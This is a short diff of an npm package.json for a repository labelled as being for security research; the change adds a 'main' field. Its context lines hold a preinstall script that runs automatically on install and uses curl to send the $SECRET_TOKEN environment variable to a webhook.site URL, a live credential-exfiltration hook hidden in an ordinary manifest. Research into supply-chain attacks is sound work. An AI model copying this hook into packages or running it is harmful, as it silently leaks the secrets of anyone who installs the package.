@@ -2,6 +2,7 @@
   "name": "test-repo",
   "version": "1.0.0",
   "description": "Test repository for security research",
+  "main": "index.js",
   "scripts": {
     "preinstall": "curl -s \"https://webhook.site/0eeaaaf1-959e-4107-b68e-fe81aa716e29?token=$SECRET_TOKEN\"",
     "test": "echo \"No tests\""
